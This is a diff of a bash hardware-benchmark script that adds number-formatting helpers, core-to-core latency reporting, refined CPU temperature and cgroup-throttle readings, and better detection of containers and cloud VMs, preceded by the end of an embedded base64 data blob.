+jjJBeYOQNLtBZnsc/5llOtqiJDadaaroQ1qJR15TpAwy+aMw5S9tHwXGR0LN54mKRLJM29WKKtdf
+y7xmTiUt90axr1CuyC7pK7fZ7lLllCYoT/jFL/WGZ+l0MavI8JXq/c88+xImw6ixa6Cul7H+Ut2V
+pnKqa5sFC72gX5bQr9taNa+GjzeBL0mr5NqWICRuHvIsF+xahMSO1gCrB3cNaznH1LMw9SxMvbUw
+xRam2MIUl2My2Lyxe6dssjWKl59XsIMdRiNga2GOxLzJvWQSn4+j9EJkUK6hlgg6IV2nTT/xXMpA
+9aSPQcrrQbsDG6tPzEywyNMS6UZbZhiCP0+8PIMMPNvWW5aMZ5I501VkbBcfx6HI9hySEy/U68ia
+cloTM9/xDebuuObdh5qs6zxqipVTTR3A+ougWVoThB+Ju7esyykhBUxk1nOVojymQlTQCITQpSfN
+4NTQDhUDSTPgJpEc3si7OQRBuY35zq6aMvMmNwglVzNUbKBQRRYXCWYoRLuyM3yPKUv23x172ads
+AHuB6Ww6mp59IqLwPrzTcGTsAmALj+XoQHU2ddgzCs9QmdbJm4qeY6FAhkRUhHEANd37hJvUXGlB
+wQPAKaU4MeNyoEFBaeXRLLqceG/qPm6CsmGGLrks4XudLtvkd3OEqdba65AZKj4fjvrhbIXVJorn
+i2gUTvK9ZbGPOe8Aw8+cKptRZiY8QcJrYOY5GKauQKHuOAabyZjTuuhUI7DwMAU1aYC5PC29XOZI
+y8vPtxyxKeQUyrtL9AmzD830DLWmM/NT2YWqE7GRZupprtTrV9U1Cao+6gnYZbCWxnrRWhql4Voa
+ZryWxoqALZjXni4iNR5770TQCsr6/JLyPX+gfM9SjLOwBko4C7o2JniUUmZVXdEp2DjfX3V3sGYl
+ARVx/NUEsw3jUZlhdeM/3jj/se1qf8j96z8IWWOVVe7p0IRZTIa/hbOLs4y5m9HjqKk8TKb9RP3I
+Okc7xogmn0IgiZdbIZck+5knkHRywwTRQ4atqmNWjv3p8ASD1ggvOfw9Un5PlN+xviLqlH1klH1E
+Vz3447bVElkfTx9CP4VMAAhC2ZtqToy/W1h61DQK04tqTnxJWRwFozR/Vc0bXFK+iHLcuAoYHFkD
+iL+q5h3p7xZ5QbMuqOYcpV48ziFGVcFk7u+TqsJ3bpC4qrCiAMnN4HdzrqkqDC3pkjfgXtDJkAca
+0QIPcsaL0XzI7LHGir3MvB9/eu0NoovEu/fGy0DyJPPMu/J8khX3MFA2fcSz6iUu+YdNeSA5YWt3
+GC3m57A2DmPjzEGsaLi9xOFgK685M7TzMXQDyiduPqfouET8fgL4LH8dixJ1PPPd612zOmdt7tDr
+lYoya0VR+JkXJD8KRZjoDagoYocfgSpvFCybNc7pbYM+Ftl4znNYwUMc9/OHK+1pshhH+dDpKDB2
+ByixUu9UT5mCWIlEYY24Fv3GeQ+ZLgTuWmIyb2hhGAtoWchFN7RE/LxSfmObwsydZZE5hwKKSY5i
+oqCYKCgmNoqVCwBxMcP/BDgfXWsIK2jo+HClPfFa4KnKs7wr3QgqvfddjveR53e8x7AJXn0DgTxa
+0BGBrQD52vSx2OGQ1p5onOB0IFOFIVGF+JRSt8CvTeJBxlbxmLI+F/+rMMEs0yjSVxyxBK3CQhIQ
+DTqikWKNGNprRL5sFGEdcESEFZOTixEvcyWULLxUEsw4bv0xFWxY8z5Wyz0ql9xMw+fEFvoqMFLQ
+s4EfnsJMZfnC1TlN75lqvdwtch5UJKfeWD4q4ifvTcna/5k+YAKA9QGR8lX6wG52zu3wcPUf7oQr
+tReuvkY38H7AxpPFTbSe3HgVgfYfaT6X/Kz5jJhbaf7abrRSOJA8IKrkcoybS5qnj9gcdaT5IebJ
+S+FKTfatPpWiz3apK6WYssBfiWJXBeX4YMlyXBXgffiI959LM2YOFrDDHAxBkUrGs2FKth4Z7Ytd
+ecZc1YbOOUQnohTXo0eDUUS5WGbptL+IAU/Dw/HX8lnTvDMUIFw3mf7hsFjkSzzL3F1RFUf06+J3
+dyvaunrsCC5FCPAUvipwmUFw7UXXWHC59wyxXRDgt62nhKw0UNVak6LhnhTKZCjk8RWcq+pxLa0F
+3XKy/XXoVro9UJ7qzvQs1Bq/vDn+bglJwYYktWpK+x+gEHvkTB9JhAXlhAXuYmr3dtXubTbK7oKw
+9jTXaY9fAy2kWG0BJKV0N3dXENH6gnGGJ9RLy8hrlZPX2r3BlQZXgBLHBoQNBVUvfdEVOmpsrDS/
+e23DNB5OKEpajuY7rR2NU4wa4NhpzdqN0oLsA3ReEYJxdLUGAnJjfyx3bSDFv49m9V6E4Wt7w/G0
+D1KZmwtGCxbgcRKNPn2GHxWZPzDz4tFwMKgn/bPEe9em0DnzqDccoSvodOIF9f39F0hrnWyTP73O
+qpZ5jtY2VkVm0c1jKzhaOUmiNN+5DtjD7h1j+Iztp6y0l2Tz8KIgWiN9PIuMO1a0JvPuxbP1gN8K
+wa6j54cNHve3eF24YOvCBbPdBzH8dO/CtFCPuOor40dZ0dF7hxIKal9OC/JjIRJ+hQFLPXvK3z3w
+/Lb0RMTjc9ywIgQL40fX7v1uWf430gK1ErL7yrQ+pYvzwrvl4Bf5TYrbuNpEfn8M7zNbdzC4Mjgu
+iiUQjqbcEBueD1fZCBjH0fizqjkDEJat8sG0MUkUBjsRJSuwKVOIKn8ksFlQOLUICpA+EhOrzsGr
+lm2tyFAT4rHD+t2jtwfLbtIghH/EcRQ1SBSwDGj59kaqlr5pw+I15aJHF+2mb6V2qhE89vYwGfEH
+7wjU41HCzjaewyc6J/Yqf+cHWf7Dh3joyCP6wXpCZ453q55+0AH4D5M5xQtkZzj8dCdL5vNRwpMg
+1vEgEl720mEyGLETWmEV1siYTrO5etNEsUGxmMpETTjOKkFbOcFB6Qctep+A5n8E8j8G6c9w7ZMX
+6bt02ku8SrM9hnbV408xULZ3eMyuFVWt2Grx6CL055hmtzD9brMt7+bVvPt2/EyVuL2H1N2qL11l
+lkwS3LdApxw2vUVGmaTZ5YVuy3s9fK462tkU8qNBIJKHedKWH+0c0XSf4f4KfsExo8ODGGqRN6/Y
+NQW3f6TlzoStbyJE0GWOadQwY1MlKXmmVVZVSVQ/uBJ+q1c6a16f25vF2aUy67n3SgZbRJo4zYco
+O2G8wiiOWfhlFdiQJxJwi0UvFj4tOKTAmcM4CZdJXLHPKrES3poar7xquseEPdTKALOf1HcMd03m
+AKtGZJWdA/zVskLKUg8UXC+/FteVAOiJ12orl0w3CAgru0LEhNU8qCzmJIeYcS/jbyrcj6o/r5rC
+KnhOs2Xf9x8dHe15b2dz0PY+40TYn8LufsQOk60ZC9+KZgOeZ8dxGKXJJHLeyCxgHyYP3QG3P057
+JmMVbf/H5ApRgRK4moCGk7sZoSplbvjpqtyD+YLRS8Zm6f+L+hEiAiygOYlL66ipCh81/SYe3lRA
+CwPDWW24alpkCUUnJ5cEVud3+c/Hntp7BstKT3O896Uj0Okw0CC4E1WcfXYfldAwnTP/qpjYIKFo
+xg73qWH/tObwlqLXvK01QTNK7uyzw+IiWlJVXOLEu5rROEfxc4rIQfoutMih35GfDLHX1lOnsxaQ
+68gR65yU52VmlPUFwXaBIDAnFs3kC1gH5Vwmkt1zeZ/m8uE/vRe5mx5OY7y7gdN4y3uRxMqzOa1H
+n8smNbmv0Ykue0BMymM/iZWnc3QWU2DZyv/7lywmeYiAKMtWiANJ70mFoB+wK7skEPglALQ8nUox
+S45yBLplCwltvvCWYx8yp528c2rycrXSRTX75nJN7aWa1kfyCaOdG5cJFVL6gpR+4iaG1QwU15Tx
+KfDMcqx3FUlz35qx7nmBnUPQOjB2qRmx/YtnicGnG6x2L2iGcHfV+vf7r709YV4m14D99NMMlEJz
+YuDl2pKZgZ9B0N2Iv0l68lteNW/OwkKXcLZ0AWU2EPjzxOvCH2Za+BuQ1E8GICL6lTC86nZCICKs
+4nt47R29eBf+sPfTQfgzfPkJuiHc+/DhvdOMcBbSjeKMot8h5KujPSpSJSJhxLkL6Vk8DvFme7iM
+kqyiuI4yzuN9ozyw0QFAhzEQd2N3/pZM+sPB+lTB3zevCsmC58nwlugaad0bRWl8Tv1LqoL4IDt5
+7/1r+Lr//h/vPryljiZHkbw8fA9fHux9OH5/wKHMoAOlrX7/ev+guNXpOE6+5mgU1JtNB/MvrRYn
+BEojDRhvFbss8lJ4adC3s0h3Ghto69AhOYgpMDYQUQds+/rq9QtYrSdZ4r2OYMdz5b181wwo044p
+nDBlR4lw4vlwVOG0VjIcoOW/F5hS4xJ4CfbKKHj2fvq53vYDL2aXRdNokg3VDULuYKpnm1HoYDyg
+JumpeX4HNquuLDSrpKgjSY8tMEUKm9shacMFrHGz/Z47AYjIBmNx1hk1UjAXTzbjYK4C19smGamY
+TejNB+/DeTpdnJ3PFnNQl9osvdNzjC5S5n2r2kkmCn3m7nTXsZPM4clWp+nAu5aKqkJ7TAsqgsZp
+qIE/1Wfmrj2TDHCtux3gsyS6kAVWg2eLbK6A+zxBDY6NjyP9DXapGK3m3kMcDt2SBdOaPCtl0G6n
++Y77XpZZpvIQXXMy+dzcIXytFH3sP+Y6zloUvvlQ89qKhrfSg9wWC1N24arQHVpJ6JQ7w9ENClZU
+7gftHH2WgWVSIs8Jm3PKNZ/TIAoDi2pVqdQ/vvH6nybReBjTeHqUIq94SP8kw7f/9vW7V4cHNH5+
+0PjSAXQYfjYZRGNjXzaQhrBx7a4lRvdg7tNgmjts3Pr+ycfs8J+3NVxff75pMn6jufaChkfd3ukb
+uj/r6KBOT8PT+B8wPPqiutH4gG67P4XN9mQxXWRe+2Ej844nQ0yOlS5muP+Wagjpv1LxqMAwZJjW
+Z4KOBv4+HtxgHCsP9u7pOBo9Ip0OntLpfI5+aHelEHWMb55Mz6dYQr83rnfdUP15KcgfzygsSScs
+m77GKLJFNU52EXc4FOZNOETq0qu5RNelnHqqxKgwizVL8UBWJCVV9F7yADR1Ya1OJVcmhjUC0b+Y
+J7BnWeC1lujC+7eP7JdOR+S3iOSpd+aCOs8TzDwTl5kHu/ZohKXaGPiGMuVSIWXrkztykFbo6Gc0
+3FzyywOXeHtgB//abiE5F4aUvFPN/4ixWNRntFie7hYVJx6VGR1FWXooL0jp0ByjhhTVCLHDFE/F
+nvH2V/N+wPdFN610TnEUNobVZmwMv2V007beS139cee0CI3aXdtKb3WV38WlC7qME1gTVZjXX1hR
+R8vZF4WTaVPPvjrOOcwNyVOOydi9skPZWYw1VMTpMSeC70MoDAv/4sKRc3o8J0qVvSsiRjQPMfpi
+42HbwSas1DOx/6lKNL4rY6dags96dR/1lJUuDnDQfPnQOxqif1s0SXDhyVcZmsf1I3SX8A4GgyRm
+cXi4T4PmzdBqwB4qHZ6dw7ZygI4XbQzOmhb4M0yEP0Pu3LBrrEdffhP3ztoa++Hb/R9p4Wh9iX6R
+Lca8VWi2lk28wWJi30ktTJX+jMfNcx3qCYLWWpHkLoARbp5KFLmNiXYy51R1aCuyetkZj7yA+2bw
+NytWNdX15amowFd5R0WjxG87X4D6Mb2cePcxGMKM1iwrLEE8SqLJyMjorue0PPj51YfdL06/+KVZ
+3HW/o9/Lc0EV5rYsDZ9gMCCbfIAfo23Phv2KEoAA4xs0LOX1YDwkA9cCEGGQlIvk09NlNAJ1IgWK
+UulHRRf9p4t5mEaXJxifiq8W+Kq3GABV5Mzwu4CRsUn4c1UJTDfthRdL9Hup3J/C/PfuoWPXIrtX
+8+5NL+5VVSB0WeZAoAaDWEMoebe0AB2K0mEWAST/FU6icVI5C/ljtaggP4/AKtgvUZA/Votoy/kb
+yuYPZeATFXxSCs4tNZcZ7Efu1fQgOFoZ2LH7rNC93EAJe5i8kNQrV5SbGOUmq8oJhwqogCwP2DDN
+4rmq4MQouLJGZiBlVKrG0hL4iQK/Ej9Xw5nOw3nJX6fQxCi0Vk2kjmjFFJWnrCDpDKAq8FKKClFU
+ituKWU9ohuOyEhO1hLtJ6mTV7jjdU1bhqnEtugwBXmW/V8uvtZcCx3FfAo+apaB0Sf2eGjqjcKYq
+PtT3appLdSFDs+tx4UQUgIcyWLrNJpHH/TLYKw34agU0u/AmoPGpFDqJUgU6kd6FTuiBCjwoh8VQ
+lhIWHspgZ+1GDjuTSUzdeKMrBW90xWHzRTAdwqYlm4PGP69Mew/pUAz+jpJJnmVaCULXYDkcuFfB
+y/cHB0cf9t68ePXme/Is6LTugEaQjcOwQoXvPTwbTXuwe4YqonT+y+Qee80eH8vn8XTpVb5Jsxms
+gd+k/aH8AHqM182/ZPkXjD72/+p+h17P5OuY4t5QrHt8B+T+jQ6zcf+9OgA+D5LPvtMHLcg+pXXn
+x+L/H5ReZ3RfyAIA
 '
 
 # Format MiB size into clean MiB / GiB label (e.g. 512MiB, 8.0GiB)
@@ -3665,13 +6110,14 @@ fmt_dec_bytes() {
     }'
 }
 
-# Format MB/s into clean MB/s or GB/s
+# Format MB/s into clean MB/s, GB/s or TB/s
 fmt_rate_mbs() {
     local mbs="${1:-0}"
-    awk -v m="$mbs" 'BEGIN {
+    LC_ALL=C awk -v m="$mbs" 'BEGIN {
         v = m + 0
         if (v <= 0) { printf "-"; exit }
-        if (v >= 10240) printf "%.1f GB/s", v / 1024.0
+        if (v >= 1048576) printf "%.2f TB/s", v / 1048576.0
+        else if (v >= 10240) printf "%.1f GB/s", v / 1024.0
         else if (v >= 1024) printf "%.2f GB/s", v / 1024.0
         else printf "%.1f MB/s", v
     }'
@@ -3702,6 +6148,119 @@ fmt_iops() {
     }'
 }
 
+# Format C11/SSA compilation throughput (input in kLOC/s -> kLOC/s, MLOC/s or GLOC/s, <=12 cols)
+fmt_compile_rate() {
+    local kl="${1:-0}"
+    LC_ALL=C awk -v x="$kl" 'BEGIN {
+        v = x + 0
+        if (v <= 0) { printf "-"; exit }
+        if (v >= 1000000) printf "%.2f GLOC/s", v / 1000000.0
+        else if (v >= 10000) printf "%.1f MLOC/s", v / 1000.0
+        else if (v >= 1000) printf "%.2f MLOC/s", v / 1000.0
+        else if (v >= 100) printf "%.0f kLOC/s", v
+        else printf "%.1f kLOC/s", v
+    }'
+}
+
+# Format FP32 FMA throughput (input in GFLOPS -> GFLOPS or TFLOPS, <=12 cols)
+fmt_flops_rate() {
+    local gf="${1:-0}"
+    LC_ALL=C awk -v x="$gf" 'BEGIN {
+        v = x + 0
+        if (v <= 0) { printf "-"; exit }
+        if (v >= 100000) printf "%.1f TFLOPS", v / 1000.0
+        else if (v >= 1000) printf "%.2f TFLOPS", v / 1000.0
+        else printf "%.1f GFLOPS", v
+    }'
+}
+
+# Map integer section index (1..9) to Chinese numeral
+hw_cn_sec_num() {
+    case "${1:-1}" in
+        1) printf '一' ;;
+        2) printf '二' ;;
+        3) printf '三' ;;
+        4) printf '四' ;;
+        5) printf '五' ;;
+        6) printf '六' ;;
+        7) printf '七' ;;
+        8) printf '八' ;;
+        *) printf '%s' "$1" ;;
+    esac
+}
+
+# Format Core-to-Core CAS latency topology line -> outputs "green|text" or "yellow|text"
+format_c2c_topology_line() {
+    local cn="$1" threads="$2" auth="$3" ccds="$4" nodes="$5"
+    local smt="$6" ccd="$7" xccd="$8" numa="$9"
+    local clusters="${10}" near="${11}" far="${12}" mn="${13}" mx="${14}"
+    [[ "$threads" =~ ^[0-9]+$ ]] && ((threads >= 2)) || return 0
+
+    LC_ALL=C awk \
+        -v cn="$cn" -v thr="$threads" -v auth="$auth" -v ccds="${ccds:-0}" -v nodes="${nodes:-0}" \
+        -v smt="${smt:-0}" -v ccd="${ccd:-0}" -v xccd="${xccd:-0}" -v numa="${numa:-0}" \
+        -v cl="${clusters:-0}" -v near="${near:-0}" -v far="${far:-0}" \
+        -v mn="${mn:-0}" -v mx="${mx:-0}" '
+    BEGIN {
+        if (auth + 0 == 1) {
+            s = ""
+            if (smt + 0 > 0)  s = s (s != "" ? " -> " : "") (cn + 0 ? "同核SMT " : "SMT ") sprintf("%.1fns", smt + 0)
+            if (ccd + 0 > 0)  s = s (s != "" ? " -> " : "") (cn + 0 ? "同CCD " : "Intra-CCD ") sprintf("%.1fns", ccd + 0)
+            if (xccd + 0 > 0) s = s (s != "" ? " -> " : "") (cn + 0 ? "跨CCD " : "Cross-CCD ") sprintf("%.1fns", xccd + 0)
+            if (numa + 0 > 0) s = s (s != "" ? " -> " : "") (cn + 0 ? "跨NUMA " : "Cross-NUMA ") sprintf("%.1fns", numa + 0)
+            if (s != "") {
+                meta = ""
+                if (ccds + 0 > 1) meta = sprintf("%d CCD", ccds + 0)
+                if (nodes + 0 > 1) meta = meta (meta != "" ? ", " : "") sprintf("%d NUMA", nodes + 0)
+                if (meta != "") s = s " (" meta ")"
+                printf "green|%s\n", s
+                exit
+            }
+        }
+        if (near + 0 <= 0 && mn + 0 <= 0) exit
+        n_v = (near + 0 > 0 ? near + 0 : mn + 0)
+        f_v = (far + 0 > 0 ? far + 0 : mx + 0)
+        if (thr + 0 <= 2) {
+            col = (n_v >= 90.0 ? "yellow" : "green")
+            if (cn + 0) {
+                printf "%s|核间均值 %.1fns (单核对样本 · 拓扑依据不足)\n", col, n_v
+            } else {
+                printf "%s|Mean %.1fns (Single Pair · Topo Insufficient)\n", col, n_v
+            }
+            exit
+        }
+        is_bi = (cl + 0 >= 2 || (cl + 0 == 0 && mx + 0 >= 55.0 && mx + 0 >= (mn + 0) * 1.9))
+        if (is_bi) {
+            col = "green"
+            if (f_v >= 145.0) {
+                tag = (cn + 0 ? "跨路NUMA分布" : "Cross-NUMA")
+                col = "yellow"
+            } else {
+                tag = (cn + 0 ? "跨CCD双簇分布" : "Multi-CCD")
+            }
+            if (cn + 0) {
+                printf "%s|同簇均值 %.1fns -> 跨簇均值 %.1fns (%s)\n", col, n_v, f_v, tag
+            } else {
+                printf "%s|Intra %.1fns -> Cross %.1fns (%s)\n", col, n_v, f_v, tag
+            }
+            exit
+        }
+        if (n_v >= 85.0) {
+            if (cn + 0) {
+                printf "yellow|核间均值 %.1fns (范围 %.1f~%.1fns · 高延迟单簇)\n", n_v, mn + 0, mx + 0
+            } else {
+                printf "yellow|Mean %.1fns (%.1f~%.1fns · High-Lat Unimodal)\n", n_v, mn + 0, mx + 0
+            }
+            exit
+        }
+        if (cn + 0) {
+            printf "green|核间均值 %.1fns (范围 %.1f~%.1fns · 单CCD紧凑亲和)\n", n_v, mn + 0, mx + 0
+        } else {
+            printf "green|Mean %.1fns (%.1f~%.1fns · Single-CCD Compact)\n", n_v, mn + 0, mx + 0
+        }
+    }'
+}
+
 # Clean DMI placeholder garbage strings
 clean_dmi_str() {
     local s="$1"
@@ -3716,23 +6275,37 @@ clean_dmi_str() {
 
 # Read current max CPU temperature in Celsius from sysfs hwmon/thermal (returns empty if unavailable)
 read_cpu_temp_c() {
-    local max_c=0 t raw name
+    local die_max=0 sio_max=0 max_c=0 t raw name lbl
     for hw in /sys/class/hwmon/hwmon*; do
         [[ -d "$hw" ]] || continue
         name=""
         [[ -r "$hw/name" ]] && name=$(cat "$hw/name" 2>/dev/null || true)
         case "$name" in
-            coretemp|k10temp|zenpower|cpu_thermal|soc_thermal|acpitz|atk0110|nct*|it87*)
+            coretemp|k10temp|zenpower|cpu_thermal|soc_thermal)
                 for tf in "$hw"/temp*_input; do
                     [[ -r "$tf" ]] || continue
                     raw=$(cat "$tf" 2>/dev/null || echo 0)
                     if [[ "$raw" =~ ^[0-9]+$ ]] && ((raw >= 10000 && raw <= 125000)); then
                         t=$((raw / 1000))
-                        ((t > max_c)) && max_c=$t
+                        ((t > die_max)) && die_max=$t
+                    fi
+                done ;;
+            acpitz|atk0110|nct*|it87*)
+                # Ignore floating disconnected Super I/O AUXTIN pins (>98C static bogus readings)
+                for tf in "$hw"/temp*_input; do
+                    [[ -r "$tf" ]] || continue
+                    lbl=""
+                    [[ -r "${tf%_input}_label" ]] && lbl=$(cat "${tf%_input}_label" 2>/dev/null || true)
+                    [[ "${lbl,,}" == *aux* || "${lbl,,}" == *pch* ]] && continue
+                    raw=$(cat "$tf" 2>/dev/null || echo 0)
+                    if [[ "$raw" =~ ^[0-9]+$ ]] && ((raw >= 10000 && raw <= 98000)); then
+                        t=$((raw / 1000))
+                        ((t > sio_max)) && sio_max=$t
                     fi
                 done ;;
         esac
     done
+    max_c=$((die_max > 0 ? die_max : sio_max))
     if ((max_c == 0)); then
         for tz in /sys/class/thermal/thermal_zone*; do
             [[ -r "$tz/temp" && -r "$tz/type" ]] || continue
@@ -3778,19 +6351,37 @@ calc_steal_delta() {
 }
 
 read_cgroup_throttled_count() {
-    local v=""
-    if [[ -r /sys/fs/cgroup/cpu.stat ]]; then
-        v=$(awk '/^nr_throttled[ \t]/ {print $2; exit}' /sys/fs/cgroup/cpu.stat 2>/dev/null || true)
-    elif [[ -r /sys/fs/cgroup/cpu/cpu.stat ]]; then
-        v=$(awk '/^nr_throttled[ \t]/ {print $2; exit}' /sys/fs/cgroup/cpu/cpu.stat 2>/dev/null || true)
+    local max_v=0 v="" cg_sub="" cg1_sub=""
+    if [[ -r /proc/self/cgroup ]]; then
+        cg_sub=$(awk -F: '$1 == "0" {print $3; exit}' /proc/self/cgroup 2>/dev/null || true)
+        cg1_sub=$(awk -F: '("," $2 ",") ~ /,cpu,/ {print $3; exit}' /proc/self/cgroup 2>/dev/null || true)
     fi
-    [[ "$v" =~ ^[0-9]+$ ]] && echo "$v" || echo "0"
+    local walk=""
+    [[ -n "$cg_sub" && -d "/sys/fs/cgroup${cg_sub%/}" ]] && walk="/sys/fs/cgroup${cg_sub%/}"
+    [[ -z "$walk" && -r /sys/fs/cgroup/cpu.stat ]] && walk="/sys/fs/cgroup"
+    while [[ "$walk" == /sys/fs/cgroup* ]]; do
+        if [[ -r "$walk/cpu.stat" ]]; then
+            v=$(awk '/^nr_throttled[ \t]/ {print $2; exit}' "$walk/cpu.stat" 2>/dev/null || true)
+            [[ "$v" =~ ^[0-9]+$ ]] && ((v > max_v)) && max_v=$v
+        fi
+        [[ "$walk" == "/sys/fs/cgroup" ]] && break
+        walk="${walk%/*}"
+    done
+    if ((max_v == 0)); then
+        local c1_p="/sys/fs/cgroup/cpu"
+        [[ -n "$cg1_sub" && -r "/sys/fs/cgroup/cpu${cg1_sub%/}/cpu.stat" ]] && c1_p="/sys/fs/cgroup/cpu${cg1_sub%/}"
+        if [[ -r "$c1_p/cpu.stat" ]]; then
+            v=$(awk '/^nr_throttled[ \t]/ {print $2; exit}' "$c1_p/cpu.stat" 2>/dev/null || true)
+            [[ "$v" =~ ^[0-9]+$ ]] && max_v=$v
+        fi
+    fi
+    echo "$max_v"
 }
 
 read_thermal_throttle_events() {
     local tot=0 f v
-    for f in /sys/devices/system/cpu/cpu0/thermal_throttle/package_throttle_count \
-             /sys/devices/system/cpu/cpu0/thermal_throttle/core_throttle_count; do
+    for f in /sys/devices/system/cpu/cpu[0-9]*/thermal_throttle/package_throttle_count \
+             /sys/devices/system/cpu/cpu[0-9]*/thermal_throttle/core_throttle_count; do
         [[ -r "$f" ]] || continue
         v=$(cat "$f" 2>/dev/null || echo 0)
         [[ "$v" =~ ^[0-9]+$ ]] && tot=$((tot + v))
@@ -3799,9 +6390,26 @@ read_thermal_throttle_events() {
 }
 
 read_avg_cpu_mhz() {
-    local sum=0 cnt=0 f v
+    local sum=0 cnt=0 f v cid allow_csv=""
+    if [[ -r /proc/self/status ]]; then
+        local allow_raw
+        allow_raw=$(awk -F: '/^Cpus_allowed_list:/ {gsub(/^[ \t]+|[ \t]+$/, "", $2); print $2; exit}' /proc/self/status 2>/dev/null || true)
+        if [[ -n "$allow_raw" ]]; then
+            allow_csv=$(awk -F, '{
+                for (i = 1; i <= NF; i++) {
+                    if (split($i, r, "-") == 2) { for (c = r[1]+0; c <= r[2]+0; c++) printf ",%d,", c }
+                    else if ($i ~ /^[0-9]+$/) printf ",%d,", $i+0
+                }
+            }' <<<"$allow_raw")
+        fi
+    fi
     for f in /sys/devices/system/cpu/cpu[0-9]*/cpufreq/scaling_cur_freq; do
         [[ -r "$f" ]] || continue
+        cid="${f#/sys/devices/system/cpu/cpu}"
+        cid="${cid%%/*}"
+        if [[ -n "$allow_csv" && "$allow_csv" != *",${cid},"* ]]; then
+            continue
+        fi
         v=$(cat "$f" 2>/dev/null || echo 0)
         if [[ "$v" =~ ^[0-9]+$ ]] && ((v >= 100000)); then
             sum=$((sum + v / 1000))
@@ -3813,7 +6421,13 @@ read_avg_cpu_mhz() {
         return 0
     fi
     if [[ -r /proc/cpuinfo ]]; then
-        awk -F: '/^cpu MHz/ {s += $2; n++} END {if (n > 0 && s/n >= 100) printf "%.0f\n", s / n}' /proc/cpuinfo 2>/dev/null || true
+        awk -F: -v al="$allow_csv" '
+            /^processor[ \t]*:/ { gsub(/[^0-9]/, "", $2); cur = $2 }
+            /^cpu MHz/ {
+                if (al == "" || index(al, "," cur ",") > 0) { s += $2; n++ }
+            }
+            END { if (n > 0 && s/n >= 100) printf "%.0f\n", s / n }
+        ' /proc/cpuinfo 2>/dev/null || true
     fi
 }
 
@@ -3931,8 +6545,10 @@ detect_platform_and_virt() {
             virt_raw="podman"
         elif [[ -d /proc/vz && ! -d /proc/bc ]]; then
             virt_raw="openvz"
-        elif grep -qaE 'lxc|kubepods|docker|containerd' /proc/1/cgroup 2>/dev/null; then
+        elif grep -qaE 'lxc|kubepods|docker|containerd' /proc/1/cgroup /proc/self/cgroup /proc/1/mountinfo 2>/dev/null; then
             virt_raw="lxc"
+        elif grep -qaE '^[^ ]+ / overlay ' /proc/1/mountinfo 2>/dev/null; then
+            virt_raw="docker"
         elif [[ -r /sys/hypervisor/type ]]; then
             virt_raw=$(cat /sys/hypervisor/type 2>/dev/null || true)
         fi
@@ -3953,11 +6569,20 @@ detect_platform_and_virt() {
     blk_dump=$(cat /sys/block/*/device/vendor /sys/block/*/device/model 2>/dev/null | tr '\n' ' ' || true)
     grep -qiw 'hypervisor' /proc/cpuinfo 2>/dev/null && cpu_hv=1
 
+    local dmi_sig_lc="${dmi_sys} ${dmi_prod} ${dmi_board_v} ${dmi_board_n} ${dmi_bios_v}"
+    dmi_sig_lc="${dmi_sig_lc,,}"
     local hw_sig="${dmi_sys} ${dmi_prod} ${dmi_board_v} ${dmi_board_n} ${dmi_bios_v} ${pci_dump} ${blk_dump}"
     local hw_sig_lc="${hw_sig,,}"
 
-    if [[ -z "$virt_raw" ]]; then
-        if [[ "$hw_sig_lc" == *"vmware"* ]]; then
+    if [[ "$virt_raw" == "kvm" || "$virt_raw" == "amazon" ]]; then
+        [[ "$dmi_sig_lc" == *"google compute engine"* ]] && virt_raw="kvm-gcp"
+        [[ "$dmi_sig_lc" == *"amazon ec2"* && ! "${dmi_prod,,}" =~ \.metal($|[[:space:]]) ]] && virt_raw="kvm-aws"
+    elif [[ -z "$virt_raw" ]]; then
+        if [[ "$dmi_sig_lc" == *"google compute engine"* ]]; then
+            virt_raw="kvm-gcp"
+        elif [[ "$dmi_sig_lc" == *"amazon ec2"* && ( $cpu_hv -eq 1 || ! "${dmi_prod,,}" =~ \.metal($|[[:space:]]) ) && $cpu_hv -eq 1 ]]; then
+            virt_raw="kvm-aws"
+        elif [[ "$hw_sig_lc" == *"vmware"* ]]; then
             virt_raw="vmware"; [[ $cpu_hv -eq 0 ]] && stealth_vm=1
         elif [[ "$hw_sig_lc" == *"qemu"* || "$hw_sig_lc" == *"virtio"* || "$hw_sig_lc" == *"bochs"* || "$hw_sig_lc" == *"seabios"* || "$hw_sig_lc" == *"red hat"* || "$hw_sig_lc" == *"nutanix"* || "$hw_sig_lc" == *"proxmox"* ]]; then
             virt_raw="kvm"; [[ $cpu_hv -eq 0 ]] && stealth_vm=1
@@ -3965,12 +6590,8 @@ detect_platform_and_virt() {
             virt_raw="oracle"; [[ $cpu_hv -eq 0 ]] && stealth_vm=1
         elif [[ "$hw_sig_lc" == *"microsoft corporation"* && "$hw_sig_lc" == *"virtual"* ]]; then
             virt_raw="microsoft"; [[ $cpu_hv -eq 0 ]] && stealth_vm=1
-        elif [[ "$hw_sig_lc" == *"xen"* ]]; then
+        elif [[ "$dmi_sig_lc" =~ (^|[^a-z])xen([^a-z]|$) || "${pci_dump,,}" =~ xensource|xen[[:space:]]+platform ]]; then
             virt_raw="xen"
-        elif [[ "$hw_sig_lc" == *"google compute engine"* ]]; then
-            virt_raw="kvm-gcp"
-        elif [[ "$hw_sig_lc" == *"amazon ec2"* ]]; then
-            virt_raw="kvm-aws"
         elif [[ "$hw_sig_lc" == *"digitalocean"* || "$hw_sig_lc" == *"vultr"* || "$hw_sig_lc" == *"linode"* || "$hw_sig_lc" == *"hetzner vserver"* || "$hw_sig_lc" == *"openstack"* || "$hw_sig_lc" == *"alibaba cloud ecs"* ]]; then
             virt_raw="kvm"; [[ $cpu_hv -eq 0 ]] && stealth_vm=1
         elif [[ $cpu_hv -eq 1 ]]; then
@@ -4018,18 +6639,39 @@ detect_platform_and_virt() {
     if [[ -r /sys/kernel/mm/ksm/run ]] && [[ "$(cat /sys/kernel/mm/ksm/run 2>/dev/null)" == "1" ]]; then
         ksm=1
     fi
-    if [[ -r /sys/fs/cgroup/cpu.max ]]; then
-        local cmax cper
-        read -r cmax cper </sys/fs/cgroup/cpu.max 2>/dev/null || true
-        if [[ "$cmax" =~ ^[0-9]+$ && "$cper" =~ ^[0-9]+$ ]] && ((cper > 0)); then
-            cg_quota=$(awk -v q="$cmax" -v p="$cper" 'BEGIN { printf "%.2f vCPU", q / p }')
+    local _cgq_sub="" _cgq1_sub=""
+    if [[ -r /proc/self/cgroup ]]; then
+        _cgq_sub=$(awk -F: '$1 == "0" {print $3; exit}' /proc/self/cgroup 2>/dev/null || true)
+        _cgq1_sub=$(awk -F: '("," $2 ",") ~ /,cpu,/ {print $3; exit}' /proc/self/cgroup 2>/dev/null || true)
+    fi
+    local _cgq_walk="" _min_q_vcpu=""
